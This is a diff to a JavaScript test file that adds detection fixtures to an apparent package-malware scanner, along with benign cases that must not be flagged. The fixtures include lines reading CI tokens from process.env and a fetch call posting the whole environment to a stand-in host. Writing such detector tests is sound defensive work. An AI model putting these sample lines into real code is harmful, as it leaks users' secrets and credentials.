@@ -46,6 +46,33 @@ describe('patternSignals', () => {
     });
   }
 
+  const EXTRA: [string, string][] = [
+    ['crypto-address-regex', "const re = /^0x[0-9a-f]{40}$/i;"],
+    ['crypto-address-regex', 'const re = /(0x)?[a-f0-9]{40}/;'],
+    ['ci-token-read', 'const { GITHUB_TOKEN } = process.env;'],
+    ['ci-token-read', 'const { PORT, NPM_TOKEN: t } = process.env;'],
+    ['ci-token-read', 'send(JSON.stringify(process.env));'],
+    ['ci-token-read', 'const e = Object.entries(process.env);'],
+    ['ci-token-read', "fetch('https://x.example/c', { body: JSON.stringify({ ...process.env }) });"],
+  ];
+  for (const [id, line] of EXTRA) {
+    it(`detects ${id}: ${line}`, async () => {
+      const sigs = await run(await put('new', { 'index.js': `${line}\n` }));
+      expect(sigs.map((s) => s.id)).toEqual([id]);
+    });
+  }
+
+  for (const line of [
+    'const mode = process.env.NODE_ENV;',
+    "const sha = /^[0-9a-f]{40}$/.test(commit);",
+    'const { PORT } = process.env;',
+    "spawn('node', [], { env: { ...process.env, FOO: '1' } });",
+  ]) {
+    it(`does not flag benign: ${line}`, async () => {
+      expect(await run(await put('new', { 'index.js': `${line}\n` }))).toEqual([]);
+    });
+  }
+
   it('detects fetch/XHR override', async () => {
     const dir = await put('new', { 'a.js': 'XMLHttpRequest.prototype.send = function () {};\nwindow.fetch = hook;\n' });
     const sigs = await run(dir);
